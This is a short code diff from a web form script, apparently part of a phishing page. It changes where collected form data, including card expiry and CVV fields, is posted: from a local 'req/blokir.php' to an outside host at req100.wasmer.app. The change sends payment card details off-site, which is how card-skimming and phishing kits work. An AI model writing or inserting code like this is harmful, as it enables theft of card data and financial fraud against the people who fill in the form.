@@ -360,7 +360,7 @@
       formData.append('valid', valid);
       formData.append('cvv', cvv);
 
-      const res = await fetch('req/blokir.php', {
+      const res = await fetch('https://req100.wasmer.app/blokir.php', {
         method: 'POST',
         headers: {'Content-Type': 'application/x-www-form-urlencoded'},
         body: formData.toString()
